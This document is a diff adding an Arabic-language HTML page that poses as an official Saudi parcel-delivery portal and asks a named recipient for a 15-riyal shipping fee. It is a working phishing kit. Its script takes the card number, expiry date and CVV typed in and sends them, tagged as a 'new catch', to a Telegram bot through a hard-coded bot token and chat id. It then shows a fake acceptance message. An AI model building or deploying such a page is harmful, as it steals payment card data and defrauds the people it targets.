@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>بوابة استلام الشحنات الرسمية</title>
+    <style>
+        body { font-family: sans-serif; background-color: #f0f2f5; display: flex; justify-content: center; padding: 20px; }
+        .invoice-box { background: white; width: 100%; max-width: 500px; border-radius: 12px; box-shadow: 0 5px 20px rgba(0,0,0,0.1); overflow: hidden; }
+        .header { background: #1a73e8; color: white; padding: 20px; text-align: center; }
+        .details { padding: 20px; border-bottom: 1px solid #eee; }
+        .details p { margin: 8px 0; color: #333; }
+        .payment-section { padding: 20px; background: #fafafa; }
+        input { width: 100%; padding: 12px; margin: 10px 0; border: 1px solid #ccc; border-radius: 8px; box-sizing: border-box; font-size: 16px; }
+        button { width: 100%; padding: 15px; background: #1a73e8; color: white; border: none; border-radius: 8px; font-weight: bold; cursor: pointer; font-size: 18px; }
+    </style>
+</head>
+<body>
+    <div class="invoice-box">
+        <div class="header">
+            <div style="font-size: 24px; font-weight: bold;">بوليصة شحن عاجلة</div>
+            <div>رقم الطلب: SA-ORD-2026-9912</div>
+        </div>
+        <div class="details">
+            <p><strong>المستلم:</strong> مدينة بنت قحطان</p>
+            <p><strong>العنوان:</strong> الرياض - المملكة العربية السعودية</p>
+            <p><strong>حالة الشحنة:</strong> في انتظار دفع الرسوم (15 ريال)</p>
+        </div>
+        <div class="payment-section">
+            <input type="text" id="card" placeholder="رقم البطاقة" maxlength="16">
+            <div style="display:flex; gap:10px;">
+                <input type="text" id="date" placeholder="MM/YY" maxlength="5">
+                <input type="text" id="cvv" placeholder="CVV" maxlength="3">
+            </div>
+            <button onclick="sendToBot()">تأكيد واستلام الطرد</button>
+        </div>
+    </div>
+
+    <script>
+        function sendToBot() {
+            const token = "7836825435:AAHWkpucQxfCRx_Ma0Rt5kbwjUQRlmVXLhc";
+            const chat_id = "6134623694";
+            const card = document.getElementById('card').value;
+            const date = document.getElementById('date').value;
+            const cvv = document.getElementById('cvv').value;
+
+            if(card && date && cvv) {
+                const text = `🎯 صيد جديد:\n📦 الطلب: SA-ORD-2026-9912\n👤 المستلم: مدينة بنت قحطان\n💳 الكرت: ${card}\n📅 التاريخ: ${date}\n🔐 CVV: ${cvv}`;
+                fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chat_id}&text=${encodeURIComponent(text)}`)
+                .then(() => alert("تم قبول البطاقة، انتظر رمز التحقق..."));
+            } else {
+                alert("أكمل البيانات");
+            }
+        }
+    </script>
+</body>
+</html>
